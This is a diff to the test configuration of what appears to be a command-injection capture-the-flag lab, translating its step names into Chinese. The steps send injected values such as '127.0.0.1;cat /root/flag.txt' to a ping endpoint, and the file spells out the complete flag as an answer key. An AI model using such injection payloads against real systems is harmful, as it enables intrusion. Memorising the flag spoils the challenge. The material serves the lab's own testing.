@@ -63,24 +63,24 @@ topology:
 
 test:
   steps:
-    - name: "Web application responds"
+    - name: "Web 应用正常响应"
       command: "curl -s http://{target.webapp}/ | grep -ci ping"
 
-    - name: "Normal ping works"
+    - name: "普通 ping 测试正常工作"
       command: "curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1' | grep -c 'bytes from'"
 
-    - name: "Command injection executes id"
+    - name: "命令注入执行 id 命令"
       command: "curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;id' | grep -c uid"
       expect: "1"
 
-    - name: "Extract token 1 via command injection"
+    - name: "通过命令注入提取令牌 1"
       command: "curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;cat /opt/cloudping/config/token.txt' | grep -E '^[a-z0-9_]+$' | head -1"
       expect: "cmd"
 
-    - name: "Extract token 2 via command injection"
+    - name: "通过命令注入提取令牌 2"
       command: "curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;cat /root/flag.txt' | grep -E '^[a-z0-9_]+$' | head -1"
       expect: "1nj3ct3d"
 
-    - name: "Verify complete flag"
+    - name: "验证完整 Flag"
       command: "echo 'OCR{cmd_1nj3ct3d}'"
       expect: "OCR{cmd_1nj3ct3d}"
